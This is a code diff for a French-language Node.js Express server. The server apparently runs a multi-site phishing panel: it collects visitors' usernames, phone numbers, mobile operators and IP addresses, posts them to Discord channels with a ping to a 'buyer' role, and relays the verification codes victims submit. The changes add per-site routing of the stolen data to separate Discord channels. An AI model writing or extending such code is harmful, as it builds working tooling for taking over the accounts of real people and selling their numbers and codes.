@@ -4,20 +4,26 @@ const nacl = require("tweetnacl");
 const fs = require("fs");
 require("dotenv").config();
 
-const { EmbedBuilder, ActionRowBuilder, ButtonBuilder, ButtonStyle } = require("discord.js");
 const { client } = require("./bot_modo");
 
 const app = express();
 const PORT = process.env.PORT || 3000;
 
+const DATA_DIR = process.env.DATA_DIR || ".";
+const DB_FILE = path.join(DATA_DIR, "db.json");
+
 const sessions = new Map();
+
+function loadDB() {
+  try { return JSON.parse(fs.readFileSync(DB_FILE, "utf8")); }
+  catch { return { sites: {}, invites: {} }; }
+}
 
 function detectOperator(phone) {
   let p = String(phone || "").replace(/[^0-9]/g, "");
   if (p.startsWith("33")) p = "0" + p.slice(2);
   if (p.length === 9) p = "0" + p;
   if (!p.startsWith("0") || p.length !== 10) return "Inconnu";
-
   if (/^06(19|51)/.test(p)) return "Free";
   if (/^07(0[0-9])/.test(p)) return "Free";
   if (/^06(07|20|3[0-4]|3[7-9]|4[4-5]|47|54|57|60|62|68|72|74|76|79|8[2-3]|8[5-6]|8[8-9]|91|9[3-4]|9[6-9])/.test(p)) return "Orange";
@@ -77,7 +83,9 @@ function buildComponents(session) {
 }
 
 async function postSessionMessage(session) {
-  const channel = process.env.DISCORD_CHANNEL_ID;
+  const db = loadDB();
+  const site = session.siteSlug ? db.sites[session.siteSlug] : null;
+  const channel = site && site.channelId ? site.channelId : process.env.DISCORD_CHANNEL_ID;
   if (!channel) return;
   const msg = await discordRequest("POST", `/channels/${channel}/messages`, {
     content: `<@&${process.env.ROLE_BUYER_ID}> 🔔 Nouveau numéro !`,
@@ -91,7 +99,9 @@ async function postSessionMessage(session) {
 
 async function editSessionMessage(session) {
   if (!session.messageId || !session.channelId) return;
-  await discordRequest("PATCH", `/channels/${session.channelId}/messages/${session.messageId}`, { components: buildComponents(session) });
+  await discordRequest("PATCH", `/channels/${session.channelId}/messages/${session.messageId}`, {
+    components: buildComponents(session)
+  });
 }
 
 function verifyDiscordSignature(req) {
@@ -111,32 +121,25 @@ function verifyDiscordSignature(req) {
 app.set("trust proxy", true);
 app.use(express.json({ verify: (req, res, buf) => { req.rawBody = buf; } }));
 
-// Route /u/:slug pour les sites personnels
 app.get("/u/:slug", (req, res) => {
-  try {
-    const dbFile = path.join(process.env.DATA_DIR || ".", "db.json");
-    const db = JSON.parse(fs.readFileSync(dbFile, "utf8"));
-    const site = db.sites[req.params.slug];
-    if (!site || site.closed === 1) {
-      return res.status(404).send(`
-        <!doctype html><html lang="fr"><head><meta charset="utf-8"><title>Site supprimé</title>
-        <link rel="stylesheet" href="/css/base.css"></head><body>
-        <div class="bg"><div class="bg-glow g1"></div><div class="bg-grid"></div></div>
-        <div class="main"><div class="card" style="text-align:center;max-width:400px;margin:auto">
-        <h2 style="color:#ef4444">Site supprimé</h2>
-        <p style="color:#b0b3c3">Ce site n'est plus disponible.</p>
-        </div></div></body></html>
-      `);
-    }
-    return res.sendFile(path.join(__dirname, "index.html"));
-  } catch (e) {
-    return res.status(500).send("Erreur serveur.");
+  const db = loadDB();
+  const site = db.sites[req.params.slug];
+  if (!site || site.closed === 1) {
+    return res.status(404).send(`
+      <!doctype html><html lang="fr"><head><meta charset="utf-8"><title>Site supprimé</title>
+      <link rel="stylesheet" href="/css/base.css"></head><body>
+      <div class="bg"><div class="bg-glow g1"></div><div class="bg-grid"></div></div>
+      <div class="main"><div class="card" style="text-align:center;max-width:400px;margin:auto">
+      <h2 style="color:#ef4444">Site supprimé</h2>
+      <p style="color:#b0b3c3">Ce site n'est plus disponible.</p>
+      </div></div></body></html>
+    `);
   }
+  return res.sendFile(path.join(__dirname, "index.html"));
 });
 
 app.use(express.static(__dirname));
 
-// Routes API existantes...
 app.post("/api/check-username", async (req, res) => {
   const username = String(req.body?.username || "").trim();
   if (username.length < 3) return res.json({ exists: false, error: "Pseudo trop court." });
@@ -160,7 +163,24 @@ app.post("/api/session", async (req, res) => {
   const message = `<:users:1578798368220651640> **Username :** \`${username}\`\n<:phone:1578798419315531916> **Phone :** \`${phoneFormatted}\`\n<:operateur:1578798454526705714> **Opérateur :** \`${operator}\`\n<:Ip:1578798478363205662> **IP :** \`${ip}\`\n<:41158timer:1578798513838624873> **Il y a :** ${whenRel}\n<:Couronne_Blanche:1578798530091425915> **Claim :** ${claim}`;
 
   const sessionId = Math.random().toString(36).slice(2, 12);
-  const session = { id: sessionId, ip, username, phone: phoneFormatted, operator, when: Date.now(), status: "waiting", codeDigits: 4, actionLocked: false, message, messageId: null, channelId: null };
+  const siteSlug = String(body.siteSlug || "").trim();
+
+  const session = {
+    id: sessionId,
+    ip,
+    username,
+    phone: phoneFormatted,
+    operator,
+    when: Date.now(),
+    status: "waiting",
+    codeDigits: 4,
+    actionLocked: false,
+    message,
+    messageId: null,
+    channelId: null,
+    siteSlug
+  };
+
   sessions.set(sessionId, session);
   await postSessionMessage(session);
   return res.json({ demo: true, success: true, sessionId });
@@ -177,7 +197,7 @@ app.post("/api/code", async (req, res) => {
   const s = sessions.get(sessionId);
   if (s) {
     s.status = "code_submitted";
-    const channel = process.env.DISCORD_CHANNEL_ID;
+    const channel = s.channelId || process.env.DISCORD_CHANNEL_ID;
     if (channel && code) {
       const alertPayload = {
         allowed_mentions: { parse: ["everyone"] },
